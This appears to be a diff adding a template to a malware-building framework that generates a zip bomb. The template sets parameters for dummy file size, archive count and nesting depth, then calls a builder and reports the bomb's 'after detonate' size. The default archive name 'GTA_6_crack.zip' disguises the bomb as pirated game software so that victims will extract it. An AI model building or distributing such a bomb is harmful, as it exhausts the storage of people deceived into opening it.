@@ -1,0 +1,33 @@
+#!name##ZipBomb
+#!itemType##worm
+#!info##Zip Bomb. It creates a small ZIP archive that takes up a lot of space when extracted. The archive is created by modifying parameters such as the size of the “dummy” files and their number,
+#!info## the number of ZIP archives containing ‘dummy’ files, and the “depth” parameter, which determines the number of nested levels in the archive and subsequent archives.
+#!info## Experimenting with these parameters yields interesting results.
+#!itemTags##LW##ZIP
+#!wormTool##_ZIPBOMB##ZipBomb
+#!wormToolA##_ZIPBOMB##0
+#!Wprocess##SimpleCode
+#!fileExt##txt
+#!FLAG_no_compiler##True
+#!Var##ZB_dummy##128##Size of dummy file in megabytes##int
+#!Var##ZB_dummy_no##1##Number of dummy files in single archive##int
+#!Var##ZB_count##16##Number of zip archive##int
+#!Var##ZB_depth##1##Archive depth. This number specifies the number of archives nested within archives, and so on. This parameter increases the target number of files exponentially.
+#!Var##ZB_dname##dummy##Dummy name file. File name within the archive.##str
+#!Var##ZB_mname##GTA_6_crack.zip##Name of master ZIP archive##str
+#!Var##ZB_pname##GTA_6_crack##Name of part ZIP archive##str
+
+
+
+{% set _ = _ZIPBOMB.setup(0, depth=ZB_depth, dummy_size=ZB_dummy, dummy_count=ZB_dummy_no, zip_count=ZB_count, dummy_name=ZB_dname, zip_name=ZB_mname, part_name=ZB_pname) %}
+{% set _ = _ZIPBOMB.build_basic_bomb() %}
+
+<<<<<<<<<<<<<<<<< ZIP BOMB FILE is located nearby in the directory. >>>>>>>>>>>>>>>>>>>>
+<<< ZipBomb Stats: >>>
+Single Dummy file size: {{_ZIPBOMB.dummy_size}} MB.
+Number of 'zip' files: {{_ZIPBOMB.stat_zip_count}}
+Zip Bomb size: {{_ZIPBOMB.stat_zip_size}} KB.
+Zip Bomb after detonate size: {{_ZIPBOMB.stat_zip_after_size}} GB.
+
+
+
